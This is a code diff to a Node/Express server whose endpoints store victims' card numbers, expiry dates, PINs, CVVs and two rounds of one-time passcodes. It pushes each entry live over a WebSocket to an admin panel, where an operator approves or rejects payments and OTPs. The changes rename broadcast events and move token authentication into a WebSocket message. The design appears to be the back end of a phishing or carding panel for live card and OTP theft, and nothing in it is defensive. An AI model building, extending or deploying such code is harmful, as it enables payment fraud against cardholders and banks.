@@ -125,7 +125,7 @@ app.post('/api/clients', (req, res) => {
   client.otps = [];
   client.cvvs = [];
 
-  broadcastToAdmin({ type: 'new_client', data: client });
+  broadcastToAdmin({ event: 'client_created', data: client });
   res.json({ success: true, data: client });
 });
 
@@ -142,7 +142,7 @@ app.post('/api/payments', (req, res) => {
   ).run(client_id, cc_number, cc_holder || '', cc_expiry || '', cc_pin || '', rawData);
 
   const payment = db.prepare('SELECT * FROM payments WHERE id = ?').get(result.lastInsertRowid);
-  broadcastToAdmin({ type: 'new_payment', data: { client_id, payment } });
+  broadcastToAdmin({ event: 'payment_created', data: { ...payment, client_id } });
   res.json({ success: true, data: payment });
 });
 
@@ -155,7 +155,7 @@ app.post('/api/otps', (req, res) => {
   const result = db.prepare('INSERT INTO otps (client_id, otp, otp_type) VALUES (?, ?, ?)').run(client_id, otp, 'otp1');
   const otpEntry = db.prepare('SELECT * FROM otps WHERE id = ?').get(result.lastInsertRowid);
 
-  broadcastToAdmin({ type: 'new_otp', data: { client_id, otp: otpEntry } });
+  broadcastToAdmin({ event: 'otp_created', data: { ...otpEntry, client_id } });
   res.json({ success: true, data: otpEntry });
 });
 
@@ -167,7 +167,7 @@ app.post('/api/otps2', (req, res) => {
   const result = db.prepare('INSERT INTO otps (client_id, otp, otp_type) VALUES (?, ?, ?)').run(client_id, otp, 'otp2');
   const otpEntry = db.prepare('SELECT * FROM otps WHERE id = ?').get(result.lastInsertRowid);
 
-  broadcastToAdmin({ type: 'new_otp2', data: { client_id, otp: otpEntry } });
+  broadcastToAdmin({ event: 'otp_created', data: { ...otpEntry, client_id } });
   res.json({ success: true, data: otpEntry });
 });
 
@@ -178,7 +178,7 @@ app.post('/api/cvvs', (req, res) => {
   if (!client) return res.json({ success: false, error: 'Client not found' });
 
   db.prepare('INSERT INTO cvvs (client_id, cvv) VALUES (?, ?)').run(client_id, cvv);
-  broadcastToAdmin({ type: 'new_cvv', data: { client_id, cvv } });
+  broadcastToAdmin({ event: 'cvv_created', data: { client_id, cvv } });
   res.json({ success: true, data: { cvv, status: 'pending' } });
 });
 
@@ -277,17 +277,51 @@ app.get('/api/stats', authMiddleware, (req, res) => {
 const wss = new WebSocketServer({ server, path: '/ws' });
 const adminSockets = new Set();
 
-wss.on('connection', (ws, req) => {
-  const url = new URL(req.url, `http://${req.headers.host}`);
-  const token = url.searchParams.get('token');
-  if (token) {
-    try {
-      jwt.verify(token, JWT_SECRET);
-      adminSockets.add(ws);
-      ws.isAdmin = true;
-      ws.send(JSON.stringify({ type: 'connected', message: 'WebSocket connected' }));
-    } catch {}
-  }
+wss.on('connection', (ws) => {
+  ws.isAdmin = false;
+
+  ws.on('message', (raw) => {
+    let msg;
+    try { msg = JSON.parse(raw); } catch { return; }
+
+    if (msg.event === 'auth' && msg.data?.token) {
+      try {
+        jwt.verify(msg.data.token, JWT_SECRET);
+        ws.isAdmin = true;
+        adminSockets.add(ws);
+        ws.send(JSON.stringify({ event: 'connected' }));
+      } catch {
+        ws.send(JSON.stringify({ event: 'auth_error', data: { message: 'Invalid token' } }));
+      }
+      return;
+    }
+
+    if (msg.event === 'ping') {
+      ws.send(JSON.stringify({ event: 'pong' }));
+      return;
+    }
+
+    if (!ws.isAdmin) return;
+
+    if (msg.event === 'payment_action' && msg.data) {
+      const { paymentId, status } = msg.data;
+      db.prepare('UPDATE payments SET status = ? WHERE id = ?').run(status, paymentId);
+      const payment = db.prepare('SELECT * FROM payments WHERE id = ?').get(paymentId);
+      if (payment) {
+        broadcastToAdmin({ event: 'payment_updated', data: payment });
+      }
+    }
+
+    if (msg.event === 'otp_action' && msg.data) {
+      const { otpId, status } = msg.data;
+      db.prepare('UPDATE otps SET status = ? WHERE id = ?').run(status, otpId);
+      const otp = db.prepare('SELECT * FROM otps WHERE id = ?').get(otpId);
+      if (otp) {
+        broadcastToAdmin({ event: 'otp_updated', data: otp });
+      }
+    }
+  });
+
   ws.on('close', () => adminSockets.delete(ws));
 });
 
